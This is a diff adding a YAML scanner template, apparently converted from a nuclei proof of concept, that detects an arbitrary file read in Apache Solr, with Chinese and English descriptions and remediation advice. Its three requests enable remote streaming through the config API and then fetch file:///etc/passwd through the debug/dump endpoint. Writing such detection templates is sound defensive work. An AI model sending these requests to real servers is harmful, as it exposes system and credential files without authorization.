@@ -1,0 +1,96 @@
+Id:
+VulnIde: 'vuln-Tss-7825'
+Name: 'Apache Solr config 任意文件读取漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/solr/admin/cores?wt=json'
+    Headers: |-
+      X-Requested-With: XMLHttpRequest
+    Remark: 'nuclei 语料原始请求（已归一化）'
+  - Method: POST
+    Url: '/solr//config'
+    Headers: |-
+      Content-Type: application/json
+    PostData: |-
+      {"set-property":{"requestDispatcher.requestParsers.enableRemoteStreaming":true}}
+    Remark: 'nuclei 语料原始请求（已归一化）'
+  - Method: POST
+    Url: '/solr//debug/dump?param=ContentStreams'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      stream.url=file:///etc/passwd
+    Remark: 'nuclei 语料原始请求（已归一化）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_all
+    Content: |-
+      responseHeader
+      status
+      QTime
+      WARNING
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: contains_any
+    Content: |-
+      200
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_all
+    Content: |-
+      stream
+      ContentStreams
+      root:x:0:0:root
+      httpMethod
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Apache Solr config 任意文件读取漏洞
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-19576），请求与匹配规则由 nuclei 模板归一化转换：请求序列 3 步，匹配规则 3 条。标签：a,p,a,c,h,e,,,s
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-19576）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=119576
+PocType: yaml
+PocNum: 3
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Apache Solr config 任意文件读取漏洞
+    Description: |
+      【语料描述】Apache Solr config 任意文件读取漏洞
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-19576），请求与匹配规则由 nuclei 模板归一化转换：请求序列 3 步，匹配规则 3 条。标签：a,p,a,c,h,e,,,s
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-19576）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-19576)
+    Description: |
+      [Corpus] Apache Solr config 任意文件读取漏洞 (xsssql aid-19576). Converted from a nuclei-format POC attached to the article; 3 normalized request step(s) and 3 matcher rule(s). Tags: a,p,a,c,h,e,,,s.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
